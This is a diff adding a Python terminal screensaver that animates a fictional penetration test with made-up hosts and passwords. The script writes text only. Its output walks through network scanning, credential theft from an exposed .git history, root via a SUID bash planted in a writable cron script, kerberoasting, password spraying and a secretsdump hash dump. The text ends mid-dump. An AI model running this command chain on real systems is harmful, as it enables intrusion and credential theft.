@@ -1,0 +1,1003 @@
+#!/usr/bin/env python3
+"""nightshift - a terminal screensaver: someone doing security work at night.
+
+Everything is fake. The script runs no commands, opens no network connections
+and reads or writes no files. Hosts, passwords and hashes are made up on the
+fly. Press any key to quit.
+"""
+import argparse
+import getpass
+import os
+import random
+import re
+import select
+import signal
+import socket
+import sys
+import termios
+import time
+import tty
+
+R = random.Random()
+HEX = "0123456789abcdef"
+ANSI = re.compile(r"\x1b\[[0-9;?]*[A-Za-z]")
+NEAR = dict(zip("abcdefghijklmnopqrstuvwxyz",
+                "s v x s w d f j o k l k n b i o w e d r y c e z t x".split()))
+
+
+class Quit(Exception):
+    pass
+
+
+def c(code, s):
+    return f"\x1b[{code}m{s}\x1b[0m"
+
+
+def hx(n):
+    return "".join(R.choice(HEX) for _ in range(n))
+
+
+class Term:
+    """Screen output plus a clock that advances exactly with the pauses."""
+
+    def __init__(self, speed):
+        self.speed = speed
+        self.t = time.time()
+        self.col = 0
+
+    def write(self, s):
+        os_write(s)
+        for ch in ANSI.sub("", s):
+            if ch in "\r\n":
+                self.col = 0
+            elif ch == "\b":
+                self.col -= 1
+            else:
+                self.col += 1
+
+    def sleep(self, d):
+        self.t += d
+        end = time.monotonic() + d / self.speed
+        while True:
+            left = end - time.monotonic()
+            if select.select([sys.stdin], [], [], max(0, left))[0]:
+                raise Quit
+            if left <= 0:
+                return
+
+    def fmt(self, f):
+        return time.strftime(f, time.localtime(self.t))
+
+
+def os_write(s):
+    sys.stdout.write(s)
+    sys.stdout.flush()
+
+
+class Shell:
+    def __init__(self, term, user, host, classic):
+        self.t = term
+        self.user, self.host, self.classic = user, host, classic
+        self.cwd = "~"
+        self.remote = None      # replaces the local prompt during ssh
+        self.sudo_until = 0
+
+    # -- basics ------------------------------------------------------------
+    def out(self, text="", delay=0.0, end="\n"):
+        self.t.write(text + end)
+        if delay:
+            self.t.sleep(delay * R.uniform(.5, 1.6))
+
+    def lines(self, text, delay=0.0):
+        for ln in text.strip("\n").split("\n"):
+            self.out(ln, delay)
+
+    def wait(self, a, b=None):
+        self.t.sleep(R.uniform(a, b if b is not None else a * 1.4))
+
+    def prompt(self):
+        if self.remote:
+            p = self.remote
+        elif self.classic:
+            p = f"[{self.user}@{self.host} {self.cwd.split('/')[-1]}]$ "
+        else:
+            p = c("32", f"{self.user}@{self.host}") + ":" + c("32", self.cwd) + "$ "
+        self.t.write(p)
+
+    # -- keyboard ------------------------------------------------------
+    def key_delay(self, prev, ch):
+        d = R.lognormvariate(-2.35, .42)            # median ~95 ms
+        if ch in "|&;'\"$(){}<>*!":
+            d += R.uniform(.05, .22)
+        if prev == " " and R.random() < .22:
+            d += R.uniform(.12, .6)
+        if prev == ch:
+            d *= .7
+        return min(d, 1.1)
+
+    def type(self, text, typos=True):
+        """Text between « » appears at once (tab, up arrow, paste)."""
+        cols = os.get_terminal_size().columns
+        prev, i = "", 0
+        while i < len(text):
+            ch = text[i]
+            if ch == "«":
+                j = text.index("»", i)
+                self.wait(.15, .5)
+                self.t.write(text[i + 1:j])
+                self.wait(.1, .35)
+                i = j + 1
+                continue
+            safe = 4 < self.t.col % cols < cols - 6
+            if typos and safe and ch in NEAR and R.random() < .016:
+                wrong = NEAR[ch]
+                extra = "" if R.random() < .5 else text[i + 1:i + 2]
+                if extra in ("«", "»", ""):
+                    extra = ""
+                self.t.write(wrong)
+                for e in extra:
+                    self.wait(.07, .14)
+                    self.t.write(e)
+                self.wait(.2, .5)
+                for _ in range(1 + len(extra)):
+                    self.t.write("\b \b")
+                    self.wait(.08, .15)
+            self.t.sleep(self.key_delay(prev, ch))
+            self.t.write(ch)
+            prev = ch
+            i += 1
+
+    def cmd(self, text, think=(1.2, 4.5), abort=False):
+        self.prompt()
+        self.wait(*think)
+        self.type(text)
+        if abort:
+            self.wait(.6, 1.8)
+            self.out("^C")
+            return
+        self.wait(.12, .6)
+        self.out()
+        if text.startswith("sudo ") and not self.remote and self.t.t > self.sudo_until:
+            self.wait(.1, .2)
+            self.secret(f"[sudo] password for {self.user}: ")
+            self.sudo_until = self.t.t + 300
+
+    def secret(self, label):
+        self.t.write(label)
+        self.wait(1.6, 3.4)
+        self.out()
+        self.wait(.25, .7)
+
+    def cd(self, text, new):
+        self.cmd(text)
+        self.cwd = new
+
+    def clear(self):
+        self.prompt()
+        self.wait(1, 3)
+        self.t.write("\x1b[H\x1b[2J")   # Ctrl-L
+        self.t.col = 0
+
+
+# -- made-up environment ----------------------------------------------------
+class World:
+    def __init__(self):
+        self.org = R.choice(["brightwell", "halvorsen", "meridia", "ostrava", "tessenderlo",
+                             "kestrel", "lindqvist", "varden", "aldermoor", "norrby"])
+        self.dom = self.org + R.choice([".internal", ".lan", ".local"])
+        self.net = f"10.{R.randint(12, 240)}.{R.randint(1, 60)}"
+        octs = sorted(R.sample(range(20, 240), 6))
+        self.dc = f"{self.net}.{R.choice([5, 10, 11])}"
+        names = ["fs01", "sql01", "portal", "print01", "wsus01", "mon01"]
+        R.shuffle(names)
+        self.ip = {n: f"{self.net}.{o}" for n, o in zip(names, octs)}
+        self.ip["dc01"] = self.dc
+        self.me = f"10.8.{R.randint(0, 9)}.{R.randint(2, 250)}"
+        first = R.sample(["anna", "bram", "carla", "dirk", "eva", "femke", "gijs", "hanna",
+                          "ivo", "joris", "karin", "lars", "marit", "niels", "olga", "pim"], 9)
+        last = R.sample(["visser", "bakker", "smit", "mulder", "bos", "vos", "peters", "dekker",
+                         "brouwer", "dijkstra", "kok", "jacobs", "prins", "blom", "post"], 9)
+        self.people = [(f, l) for f, l in zip(first, last)]
+        self.users = [f"{f[0]}.{l}" for f, l in self.people]
+        self.da = "adm_" + self.people[0][1]
+        self.db_pw = R.choice(["Harbor", "Mill", "Bridge", "Anchor"]) + str(R.randint(100, 999)) + "db"
+        self.ldap_pw = f"{self.org[:3].title()}-portal!{R.randint(1000, 9999)}"
+        self.sql_pw = R.choice(["Butterfly", "Liverpool", "Sunshine", "Chocolate"]) + str(R.randint(10, 99)) + "!"
+        self.da_pw = R.choice(["Winter", "Autumn", "Spring"]) + "-" + str(R.randint(100, 999)) + "-" + R.choice(["Bicycle", "Lantern", "Tulip"])
+
+    def fqdn(self, n):
+        return f"{n}.{self.dom}"
+
+
+def dur(s):
+    return f"{int(s) // 3600}:{int(s) // 60 % 60:02d}:{int(s) % 60:02d}"
+
+
+def nmap_start(sh):
+    # Fedora ships nmap 7.92
+    sh.wait(.3, .7)
+    sh.out("Starting Nmap 7.92 ( https://nmap.org ) at " + sh.t.fmt("%Y-%m-%d %H:%M %Z"))
+    return sh.t.t
+
+
+def nmap_stats(sh, t0, total, kind, points):
+    """The operator hits space now and then to check progress."""
+    for p in points:
+        sh.t.sleep(max(.1, t0 + total * p - sh.t.t))
+        el = sh.t.t - t0
+        pct = min(99.0, p * 100 * R.uniform(.96, 1.02))
+        left = el * (100 - pct) / pct
+        etc = time.strftime("%H:%M", time.localtime(sh.t.t + left))
+        sh.out(f"Stats: {dur(el)} elapsed; 0 hosts completed (1 up), 1 undergoing {kind}")
+        sh.out(f"{kind} Timing: About {pct:.2f}% done; ETC: {etc} ({dur(left)} remaining)")
+    sh.t.sleep(max(.1, t0 + total - sh.t.t))
+
+
+def ls_dirs(items):
+    return "  ".join(c("1;34", i[:-1]) if i.endswith("/") else i for i in items)
+
+
+# -- campaign 1: web server, then the domain ------------------------------
+def web(sh, w):
+    P, ip = w.fqdn("portal"), w.ip["portal"]
+    stg = w.fqdn("staging")
+    sh.cmd(f"mkdir -p work/{w.org} && cd $_")
+    sh.cwd = f"~/work/{w.org}"
+    sh.cmd("ip -br a")
+    sh.lines(f"""
+lo               UNKNOWN        127.0.0.1/8 ::1/128 
+wlp0s20f3        UP             192.168.1.{R.randint(20, 200)}/24 fe80::{hx(4)}:{hx(4)}:{hx(4)}:{hx(4)}/64 
+tun0             UNKNOWN        {w.me}/24 fe80::{hx(4)}:{hx(4)}:{hx(4)}:{hx(4)}/64 """)
+    sh.cmd(f"sudo nmap -sn {w.net}.0/24 -oA sweep")
+    t0 = nmap_start(sh)
+    sh.wait(3, 6)
+    hosts = sorted(w.ip.items(), key=lambda kv: int(kv[1].split(".")[3]))
+    for n, a in hosts:
+        sh.out(f"Nmap scan report for {w.fqdn(n)} ({a})")
+        sh.out(f"Host is up (0.0{R.randint(11, 39)}s latency).", .03)
+    sh.out(f"Nmap done: 256 IP addresses ({len(hosts)} hosts up) scanned in {sh.t.t - t0:.2f} seconds")
+    sh.cmd("grep Up sweep.gnmap | cut -d' ' -f2 | tee hosts.txt", (4, 9))
+    for _, a in hosts:
+        sh.out(a)
+
+    sh.cmd(f"sudo nmap -sS -p- --min-rate 2000 {ip} -oA portal-tcp", (3, 7))
+    t0 = nmap_start(sh)
+    nmap_stats(sh, t0, R.uniform(28, 45), "SYN Stealth Scan", sorted(R.uniform(.2, .85) for _ in range(R.randint(1, 2))))
+    sh.lines(f"""
+Nmap scan report for {P} ({ip})
+Host is up (0.0{R.randint(12, 30)}s latency).
+Not shown: 65532 closed tcp ports (reset)
+PORT     STATE SERVICE
+22/tcp   open  ssh
+80/tcp   open  http
+9100/tcp open  jetdirect
+""")
+    sh.out(f"\nNmap done: 1 IP address (1 host up) scanned in {sh.t.t - t0:.2f} seconds")
+    sh.cmd(f"«sudo nmap »-sCV -p22,80,9100 {ip} -oA portal-svc", (3, 7))
+    t0 = nmap_start(sh)
+    sh.wait(11, 17)
+    fp = lambda: ":".join(hx(2) for _ in range(16))
+    sh.lines(f"""
+Nmap scan report for {P} ({ip})
+Host is up (0.0{R.randint(12, 30)}s latency).
+
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.10 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   256 {fp()} (ECDSA)
+|_  256 {fp()} (ED25519)
+80/tcp   open  http    nginx 1.18.0 (Ubuntu)
+|_http-server-header: nginx/1.18.0 (Ubuntu)
+|_http-title: Did not follow redirect to http://{P}/
+9100/tcp open  http    Golang net/http server (Go-IPFS json-rpc or InfluxDB API)
+|_http-title: Node Exporter
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .""")
+    sh.out(f"Nmap done: 1 IP address (1 host up) scanned in {sh.t.t - t0:.2f} seconds")
+
+    sh.cmd(f"curl -sI http://{P}/", (5, 12))
+    sh.wait(.05, .2)
+    sh.lines(f"""
+HTTP/1.1 302 FOUND
+Server: nginx/1.18.0 (Ubuntu)
+Date: {time.strftime('%a, %d %b %Y %H:%M:%S GMT', time.gmtime(sh.t.t))}
+Content-Type: text/html; charset=utf-8
+Content-Length: 199
+Connection: keep-alive
+Location: /login?next=%2F
+Vary: Cookie
+""")
+    sh.out()
+    sh.cmd(f"ffuf -w ~/lists/«subdomains-top1million-5000.txt» -u http://{ip}/ -H 'Host: FUZZ.{w.dom}' -fs 178", (4, 9))
+    ffuf(sh, w, ip)
+    sh.cmd(f"echo '{ip} {stg}' | sudo tee -a /etc/hosts", (2, 5))
+    if sh.t.t > sh.sudo_until:
+        sh.secret(f"[sudo] password for {sh.user}: ")
+        sh.sudo_until = sh.t.t + 300
+    sh.out(f"{ip} {stg}")
+    sh.cmd(f"curl -s http://{stg}/ | head -20")
+    sh.wait(.1, .3)
+    sh.lines(f"""
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>{w.org.title()} Portal (staging)</title>
+  <link rel="stylesheet" href="/static/css/main.css?v=1.8.2">
+</head>
+<body class="login">
+  <!-- build 1.8.2-rc1 -->
+  <form method="post" action="/login">
+    <input type="hidden" name="csrf_token" value="{hx(40)}">""")
+    sh.cmd(f"curl -s http://{stg}/robots.txt", (4, 9))
+    sh.lines("User-agent: *\nDisallow: /")
+    sh.cmd(f"«curl -s http://{stg}/».git/HEAD", (1, 3))
+    sh.wait(.05, .15)
+    sh.out("ref: refs/heads/main")
+    sh.cmd(f"git-dumper http://{stg}/.git/ src", (2, 4))
+    B = f"http://{stg}/.git/"
+    sh.wait(.5, 1)
+    sh.out(f"[-] Testing {B}HEAD [200]", .1)
+    sh.out(f"[-] Testing {B} [403]", .1)
+    sh.out("[-] Fetching common files", .1)
+    for f, s in (("../.gitignore", 404), ("COMMIT_EDITMSG", 200), ("description", 200),
+                 ("hooks/applypatch-msg.sample", 200), ("hooks/post-commit.sample", 404),
+                 ("hooks/pre-commit.sample", 200), ("hooks/update.sample", 200),
+                 ("index", 200), ("info/exclude", 200), ("objects/info/packs", 404)):
+        sh.out(f"[-] Fetching {(B + f).replace('.git/../', '')} [{s}]", .03)
+    sh.out("[-] Finding refs/", .1)
+    for f, s in (("FETCH_HEAD", 404), ("ORIG_HEAD", 200), ("config", 200), ("logs/HEAD", 200),
+                 ("logs/refs/heads/main", 200), ("packed-refs", 404), ("refs/heads/main", 200)):
+        sh.out(f"[-] Fetching {B}{f} [{s}]", .03)
+    sh.out("[-] Finding packs", .1)
+    sh.out("[-] Finding objects", .2)
+    sh.out("[-] Fetching objects", .1)
+    for _ in range(R.randint(70, 130)):
+        sh.out(f"[-] Fetching {B}objects/{hx(2)}/{hx(38)} [200]", R.choice([0, 0, .02, .08]))
+    sh.out("[-] Running git checkout .", .3)
+    sh.out("Updated 41 paths from the index")
+
+    sh.cmd("cd src && ls")
+    sh.cwd += "/src"
+    sh.out(ls_dirs(["app/", "deploy/", "docker-compose.yml", "migrations/", "README.md",
+                    "requirements.txt", "tests/", "wsgi.py"]))
+    sh.cmd("git log --oneline | head", (2, 4))
+    hs = [hx(7) for _ in range(9)]
+    msgs = ["fix redirect loop after session timeout", "bump gunicorn", "staging vhost",
+            "ldap: retry on connection reset", "move secrets out of repo", "add csv export for invoices",
+            "backup job", "ldap login", "initial import"]
+    for h, m in zip(hs, msgs):
+        sh.out(f"{h} {m}")
+    sh.cmd(f"git show {hs[4]}", (3, 6))
+    f, l = w.people[1]
+    sh.lines(c("33", f"commit {hs[4]}{hx(33)}") + f"""
+Author: {f.title()} {l.title()} <{w.users[1]}@{w.dom}>
+Date:   {time.strftime('%a %b %-d 16:41:07 %Y %z', time.localtime(sh.t.t - 86400 * R.randint(60, 200)))}
+
+    move secrets out of repo
+
+""" + c("1", "diff --git a/deploy/portal.env b/deploy/portal.env") + "\n"
+        + c("1", "deleted file mode 100644") + "\n" + c("1", f"index {hx(7)}..0000000") + "\n"
+        + c("1", "--- a/deploy/portal.env") + "\n" + c("1", "+++ /dev/null") + "\n"
+        + c("36", "@@ -1,6 +0,0 @@") + "\n"
+        + "\n".join(c("31", x) for x in (
+            "-FLASK_ENV=production", f"-SECRET_KEY={hx(48)}",
+            f"-DATABASE_URL=postgresql://deploy:{w.db_pw}@127.0.0.1:5432/portal",
+            "-REDIS_URL=redis://127.0.0.1:6379/0", "-LDAP_CONFIG=/etc/portal/ldap.ini", "-WORKERS=4")))
+    sh.cmd("cd ..", (6, 12))
+    sh.cwd = f"~/work/{w.org}"
+    sh.cmd(f"echo 'staging .git exposed, db creds in history ({hs[4]}): deploy / {w.db_pw}' >> notes.md")
+    sh.cmd(f"ssh deploy@{P}", (2, 5))
+    sh.wait(.3, .6)
+    sh.out(f"The authenticity of host '{P} ({ip})' can't be established.")
+    key = "".join(R.choice("ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz0123456789+/") for _ in range(43))
+    sh.out(f"ED25519 key fingerprint is SHA256:{key}.")
+    sh.out("This key is not known by any other names.")
+    sh.out("Are you sure you want to continue connecting (yes/no/[fingerprint])? ", end="")
+    sh.wait(1, 2)
+    sh.type("yes", typos=False)
+    sh.out()
+    sh.out(f"Warning: Permanently added '{P}' (ED25519) to the list of known hosts.")
+    sh.secret(f"deploy@{P}'s password: ")
+    sh.wait(.4, .9)
+    portal_shell(sh, w)
+
+
+def ffuf(sh, w, ip):
+    sh.wait(.1, .2)
+    sh.out(r"""
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v2.1.0-dev
+________________________________________________
+""")
+    for k, v in (("Method", "GET"), ("URL", f"http://{ip}/"),
+                 ("Wordlist", f"FUZZ: /home/{sh.user}/lists/subdomains-top1million-5000.txt"),
+                 ("Header", f"Host: FUZZ.{w.dom}"), ("Follow redirects", "false"), ("Calibration", "false"),
+                 ("Timeout", "10"), ("Threads", "40"),
+                 ("Matcher", "Response status: 200-299,301,302,307,401,403,405,500"),
+                 ("Filter", "Response size: 178")):
+        sh.out(f" :: {k:<16} : {v}")
+    sh.out("________________________________________________\n")
+    total, n, t0 = 4989, 0, sh.t.t
+    hits = [(R.randint(80, 400), "portal", 302, 199, 18, 6), (R.randint(1200, 3500), "staging", 200, 2741, 611, 74)]
+    cols = os.get_terminal_size().columns
+    while n < total:
+        sh.wait(.1, .13)
+        n = min(total, n + R.randint(38, 72))
+        while hits and n > hits[0][0]:
+            _, name, st, sz, wd, ln = hits.pop(0)
+            sh.out(f"\r\x1b[2K{c('32' if st == 200 else '34', name):<33} [Status: {st}, Size: {sz}, Words: {wd}, Lines: {ln}, Duration: {R.randint(15, 60)}ms]")
+        el = sh.t.t - t0
+        line = f":: Progress: [{n}/{total}] :: Job [1/1] :: {int(n / el)} req/sec :: Duration: [{dur(el)}] :: Errors: 0 ::"
+        sh.out("\r\x1b[2K" + line[:cols - 1], end="")
+    sh.out()
+
+
+def portal_shell(sh, w):
+    kern = f"5.15.0-{R.randint(118, 134)}-generic"
+    pids = R.randint(700, 990)
+    now = sh.t.t
+    sh.lines(f"""
+Welcome to Ubuntu 22.04.5 LTS (GNU/Linux {kern} x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/pro
+
+  System load:  0.0{R.randint(1, 9)}               Processes:             {R.randint(118, 160)}
+  Usage of /:   {R.randint(31, 78)}.{R.randint(1, 9)}% of 38.09GB   Users logged in:       0
+  Memory usage: {R.randint(22, 61)}%               IPv4 address for ens18: {w.ip['portal']}
+  Swap usage:   0%
+
+{R.randint(12, 64)} updates can be applied immediately.
+To see these additional updates run: apt list --upgradable
+
+""")
+    sh.out(f"Last login: {time.strftime('%a %b %e %H:%M:%S %Y', time.localtime(now - 86400 * R.randint(3, 11) - R.randint(0, 9999)))} from {w.net}.{R.randint(100, 250)}")
+    base = c("1;32", "deploy@portal") + ":"
+    def at(d):
+        sh.remote = base + c("1;34", d) + "$ "
+    at("~")
+    sh.cmd("id", (1, 2))
+    sh.out("uid=1001(deploy) gid=1001(deploy) groups=1001(deploy),998(backup-ops)")
+    sh.cmd("sudo -l", (1, 2))
+    sh.secret("[sudo] password for deploy: ")
+    sh.out("Sorry, user deploy may not run sudo on portal.")
+    sh.cmd("ss -tln")
+    sh.lines("""
+State    Recv-Q   Send-Q     Local Address:Port     Peer Address:Port  Process  
+LISTEN   0        511              0.0.0.0:80            0.0.0.0:*              
+LISTEN   0        2048           127.0.0.1:8000          0.0.0.0:*              
+LISTEN   0        4096       127.0.0.53%lo:53            0.0.0.0:*              
+LISTEN   0        128              0.0.0.0:22            0.0.0.0:*              
+LISTEN   0        244            127.0.0.1:5432          0.0.0.0:*              
+LISTEN   0        511            127.0.0.1:6379          0.0.0.0:*              
+LISTEN   0        4096                   *:9100                *:*              
+LISTEN   0        128                 [::]:22               [::]:*              """)
+    sh.cmd("cat /etc/portal/«ldap.ini»", (3, 7))
+    sh.out("cat: /etc/portal/ldap.ini: Permission denied")
+    ini = f"""[ldap]
+uri = ldap://{w.fqdn('dc01')}
+base_dn = {','.join('DC=' + x for x in w.dom.split('.'))}
+bind_dn = {w.dom.split('.')[0].upper()}\\svc_portal
+bind_pw = {w.ldap_pw}
+user_filter = (&(objectClass=user)(sAMAccountName=%s))"""
+    sh.cmd("ls -la /etc/portal/", (1, 2.5))
+    d = lambda k: time.strftime("%b %e %H:%M", time.localtime(now - 86400 * k - k * 5417 % 36000))
+    sh.lines(f"""
+total 16
+drwxr-xr-x   2 root root   4096 {d(80)} .
+drwxr-xr-x 104 root root   4096 {d(6)} ..
+-rw-r-----   1 root portal  {len(ini) + 1} {d(80)} ldap.ini
+-rw-r--r--   1 root root    388 {d(80)} logging.yml""".replace(" .\n", " " + c("1;34", ".") + "\n").replace(" ..\n", " " + c("1;34", "..") + "\n"))
+    sh.cmd("ps aux | grep -v '\\]$' | tail -12", (2, 5))
+    today = time.strftime("%b%d", time.localtime(now - 86400 * 6))
+    for u, pid, vsz, rss, cmd in (
+            ("postgres", pids + 11, 218032, 29440, "/usr/lib/postgresql/14/bin/postgres -D /var/lib/postgresql/14/main"),
+            ("redis", pids + 20, 66100, 6912, "/usr/bin/redis-server 127.0.0.1:6379"),
+            ("root", pids + 44, 55216, 1660, "nginx: master process /usr/sbin/nginx -g daemon on; master_process on;"),
+            ("www-data", pids + 45, 55880, 5668, "nginx: worker process"),
+            ("portal", pids + 71, 34504, 26112, "/srv/portal/venv/bin/python3 /srv/portal/venv/bin/gunicorn -w 4 wsgi:app"),
+            ("portal", pids + 83, 412960, 71936, "/srv/portal/venv/bin/python3 /srv/portal/venv/bin/gunicorn -w 4 wsgi:app")):
+        sh.out(f"{u:<9}{pid:>7}  0.0  {rss / 81920:.1f} {vsz:>6} {rss:>5} ?        S    {today}   0:{R.randint(10, 59)} {cmd}")
+    p2 = R.randint(41000, 88000)
+    clk = sh.t.fmt("%H:%M")
+    sh.out(f"deploy  {p2:>8}  0.0  0.0   8664  5376 pts/0    Ss   {clk}   0:00 -bash")
+    sh.out(f"deploy  {p2 + 61:>8}  0.0  0.0  10072  1600 pts/0    R+   {clk}   0:00 ps aux")
+    cron = "*/2 * * * * root /opt/backup/run.sh >> /var/log/backup.log 2>&1"
+    script = '''#!/bin/bash
+set -e
+STAMP=$(date +%F-%H%M)
+sudo -u postgres pg_dump portal | gzip > /var/backups/portal-$STAMP.sql.gz
+find /var/backups -name 'portal-*.gz' -mmin +1440 -delete'''
+    sh.cmd("ls -l /etc/cron.d/", (3, 6))
+    sh.lines(f"total 8\n-rw-r--r-- 1 root root 201 Jan  8  2022 e2scrub_all\n"
+             f"-rw-r--r-- 1 root root  {len(cron) + 1} {d(75)} portal-backup")
+    sh.cmd("cat /etc/cron.d/«portal-backup»", (1, 2))
+    sh.out(cron)
+    sh.cmd("ls -l /opt/backup/", (1, 2))
+    sh.lines(f"total 4\n-rwxrwxr-x 1 root backup-ops {len(script) + 1} {d(75)} " + c("1;32", "run.sh"))
+    sh.cmd("cat /opt/backup/run.sh", (1, 2))
+    sh.lines(script)
+    sh.cmd("cp /opt/backup/run.sh /tmp/.run.bak", (5, 10))
+    sh.cmd("echo 'install -m 4755 /bin/bash /var/tmp/.b' >> /opt/backup/run.sh", (2, 4))
+    due = (int(sh.t.t) // 120 + 1) * 120 + 2
+    text, think = "ls -l /var/tmp/.b", (2, 4)
+    while sh.t.t + 35 < due:
+        sh.cmd(text, think)
+        if text == "date":
+            sh.out(sh.t.fmt("%a %b %e %I:%M:%S %p %Z %Y"))
+        else:
+            sh.out("ls: cannot access '/var/tmp/.b': No such file or directory")
+        text, think = R.choice(["«ls -l /var/tmp/.b»", "«ls -l /var/tmp/.b»", "date"]), (9, 24)
+    sh.t.sleep(max(0, due - sh.t.t))
+    sh.cmd("«ls -l /var/tmp/.b»", (1, 3))
+    made = time.strftime("%b %e %H:%M", time.localtime(due))
+    sh.out(f"-rwsr-xr-x 1 root root 1396520 {made} " + c("37;41", "/var/tmp/.b"))
+    sh.cmd("/var/tmp/.b -p", (1, 2))
+    sh.remote = ".b-5.1# "
+    sh.cmd("id", (.6, 1.5))
+    sh.out("uid=1001(deploy) gid=1001(deploy) euid=0(root) groups=1001(deploy),998(backup-ops)")
+    sh.cmd("cat /etc/portal/ldap.ini", (1, 2))
+    sh.lines(ini)
+    sh.cmd("cat /tmp/.run.bak > /opt/backup/run.sh; rm /tmp/.run.bak /var/tmp/.b", (5, 10))
+    sh.cmd("tail -2 /opt/backup/run.sh", (1, 2))
+    sh.lines("\n".join(script.split("\n")[-2:]))
+    sh.cmd("exit", (1, 2))
+    sh.out("exit")
+    at("~")
+    sh.cmd("«exit»", (.4, 1))
+    sh.out("logout")
+    sh.out(f"Connection to {w.fqdn('portal')} closed.")
+    sh.remote = None
+
+
+def nxc(sh, ip, host, mark, msg):
+    col = {"*": "1;34", "+": "1;32", "-": "1;31"}.get(mark)
+    pre = f"{c('1;34', 'SMB')}         {ip:<15} 445    {host.upper():<16} "
+    sh.out(pre + (c(col, f"[{mark}]") + " " if col else "") + msg)
+
+
+def nxc_info(sh, w, ip, host, build="Windows Server 2022 Build 20348"):
+    sign = host == "dc01"
+    nxc(sh, ip, host, "*", f"{build} x64 (name:{host.upper()}) (domain:{w.dom}) (signing:{sign}) (SMBv1:False)")
+
+
+def domain(sh, w):
+    nb = w.dom.split(".")[0].upper()
+    sh.cmd(f"echo 'root on portal via writable cron script. ldap bind: svc_portal' >> notes.md", (2, 5))
+    n = w.ldap_pw.split("!")[1]
+    sh.cmd(f"nxc smb {w.dc} -u svc_portal -p \"{w.ldap_pw}\"", (2, 5))
+    sh.out(f"bash: !{n}: event not found")
+    sh.cmd(f"«nxc smb {w.dc} -u svc_portal -p »'{w.ldap_pw}'", (1, 2.5))
+    sh.wait(1.2, 2)
+    nxc_info(sh, w, w.dc, "dc01")
+    sh.wait(.2, .5)
+    nxc(sh, w.dc, "dc01", "+", f"{w.dom}\\svc_portal:{w.ldap_pw} ")
+    sh.cmd(f"«nxc smb {w.dc} -u svc_portal -p '{w.ldap_pw}'» --users", (1, 3))
+    sh.wait(1.2, 2)
+    nxc_info(sh, w, w.dc, "dc01")
+    sh.wait(.2, .5)
+    nxc(sh, w.dc, "dc01", "+", f"{w.dom}\\svc_portal:{w.ldap_pw} ")
+    sh.wait(.2, .5)
+    nxc(sh, w.dc, "dc01", "", c("1;33", f"{'-Username-':<30}{'-Last PW Set-':<20}{'-BadPW-':<8}-Description-"))
+    desc = {"Administrator": "Built-in account for administering the computer/domain",
+            "Guest": "Built-in account for guest access to the computer/domain",
+            "krbtgt": "Key Distribution Center Service Account", "svc_sql": "MSSQL service"}
+    users = ["Administrator", "Guest", "krbtgt", w.da] + w.users + ["svc_portal", "svc_sql"]
+    for u in users:
+        when = "<never>" if u == "Guest" else time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(sh.t.t - R.randint(10, 900) * 86400 - R.randint(0, 40000)))
+        nxc(sh, w.dc, "dc01", "", f"{u:<30}{when:<20}{R.choice([0, 0, 0, 0, 1]):<8}{desc.get(u, '')}")
+    nxc(sh, w.dc, "dc01", "*", f"Enumerated {len(users)} local users: {nb}")
+
+    sh.cmd(f"GetUserSPNs.py {w.dom}/svc_portal:'{w.ldap_pw}' -dc-ip {w.dc} -request -outputfile tgs.txt", (5, 10))
+    sh.wait(1, 1.8)
+    sh.out("Impacket v0.12.0 - Copyright Fortra, LLC and its affiliated companies \n")
+    spn = f"MSSQLSvc/{w.fqdn('sql01')}:1433"
+    pls = time.strftime("%Y-%m-%d %H:%M:%S.", time.localtime(sh.t.t - 700 * 86400 - R.randint(0, 40000))) + str(R.randint(100000, 999999))
+    ll = time.strftime("%Y-%m-%d %H:%M:%S.", time.localtime(sh.t.t - 40000)) + str(R.randint(100000, 999999))
+    L = len(spn)
+    sh.out(f"{'ServicePrincipalName':<{L}}  Name     MemberOf  {'PasswordLastSet':<26}  {'LastLogon':<26}  Delegation ")
+    sh.out(f"{'-' * L}  -------  --------  {'-' * 26}  {'-' * 26}  ----------")
+    sh.out(f"{spn}  svc_sql            {pls}  {ll}             ")
+    sh.out("\n\n")
+    sh.wait(.3, .8)
+    sh.out("[-] CCache file is not found. Skipping...")
+    sh.cmd("hashcat -m 13100 tgs.txt ~/lists/rockyou.txt -r /usr/share/hashcat/rules/«best64.rule»", (3, 6))
+    crack(sh, w, f"$krb5tgs$23$*svc_sql${w.dom.upper()}${w.dom}/svc_sql*${hx(32)}${hx(2 * R.randint(1040, 1090))}")
+    sh.cmd(f"nxc smb hosts.txt -u svc_sql -p '{w.sql_pw}'", (3, 6))
+    sh.wait(1.5, 2.5)
+    wins = [h for h in ("fs01", "sql01", "wsus01", "print01", "dc01")]
+    R.shuffle(wins)
+    for h in wins:
+        nxc_info(sh, w, w.ip[h], h)
+        sh.wait(.02, .2)
+    R.shuffle(wins)
+    for h in wins:
+        sh.wait(.05, .4)
+        nxc(sh, w.ip[h], h, "+", f"{w.dom}\\svc_sql:{w.sql_pw} " + (c("1;33", "(Pwn3d!)") if h == "sql01" else ""))
+    sh.cmd(f"secretsdump.py {w.dom}/svc_sql:'{w.sql_pw}'@{w.ip['sql01']}", (3, 7))
+    sh.wait(.8, 1.4)
+    lm = "aad3b435b51404eeaad3b435b51404ee"
+    empty = "31d6cfe0d16ae931b73c59d7e0c089c0"
+    sh.out("Impacket v0.12.0 - Copyright Fortra, LLC and its affiliated companies \n")
+    sh.wait(.4, .9)
+    sh.out("[*] Service RemoteRegistry is in stopped state", .3)
+    sh.out("[*] Starting service RemoteRegistry", 1)
+    sh.out(f"[*] Target system bootKey: 0x{hx(32)}", .8)
+    sh.out("[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)", .3)
+    sh.out(f"Administrator:500:{lm}:{hx(32)}:::", .05)
+    sh.out(f"Guest:501:{lm}:{empty}:::", .05)
